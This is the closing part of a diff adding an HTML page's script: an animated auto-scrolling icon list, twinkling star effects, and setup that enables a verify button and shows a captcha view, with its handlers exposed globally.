+        function startScroll() {
+            // Only start scroll if not already running
+            if (scrollInterval) return; 
+            
+            const step = (timestamp) => {
+                if (!lastTimestamp) lastTimestamp = timestamp;
+                const elapsed = timestamp - lastTimestamp;
+                lastTimestamp = timestamp;
+
+                if (iconsContainer) {
+                    // Normalize scroll step based on elapsed time
+                    iconsContainer.scrollTop += scrollSpeed * (elapsed / (1000 / 60)); 
+                    
+                    // Reset scroll position if it reaches the end of the first set of items (half the container height)
+                    if (iconsContainer.scrollTop >= iconsContainer.scrollHeight / 2) {
+                        iconsContainer.scrollTop = 0; 
+                    }
+                }
+
+                scrollInterval = requestAnimationFrame(step);
+            };
+            scrollInterval = requestAnimationFrame(step);
+        }
+
+        function stopScroll() {
+            // Stop scroll only if the screen size is large (desktop) or if specifically needed
+            // For mobile, we often keep it scrolling to simulate an effect
+            if (scrollInterval) {
+                cancelAnimationFrame(scrollInterval);
+                scrollInterval = null;
+                lastTimestamp = null; 
+            }
+        }
+
+        function createStars() {
+            const starsContainer = document.getElementById('stars');
+            if (starsContainer) {
+                starsContainer.innerHTML = ''; // Clear existing stars if any
+                for(let i = 0; i < 30; i++) {
+                    const star = document.createElement('div');
+                    star.className = 'star';
+                    star.style.top = `${Math.random() * 100}%`;
+                    star.style.left = `${Math.random() * 100}%`;
+                    star.style.animationDelay = `${Math.random() * 2}s`;
+                    star.style.animationDuration = `${1.5 + Math.random() * 1}s`;
+                    starsContainer.appendChild(star);
+                }
+            }
+        }
+
+        // --- Initialization ---
+        window.onload = () => {
+             // Enable the button after a slight delay
+             setTimeout(() => {
+                verifyButton.disabled = false;
+             }, 500);
+             
+             // Ensure initial view is Captcha
+             showView(captchaView);
+        };
+        
+        // Expose functions globally for HTML attributes (onmouseover, onclick, etc.)
+        window.toggleMusic = toggleMusic;
+        window.startScroll = startScroll;
+        window.stopScroll = stopScroll;
+        window.startCaptchaVerification = startCaptchaVerification;
+        window.handleLogin = handleLogin;
+        window.showCustomAlert = showCustomAlert;
+    </script>
+</body>
+</html>
+
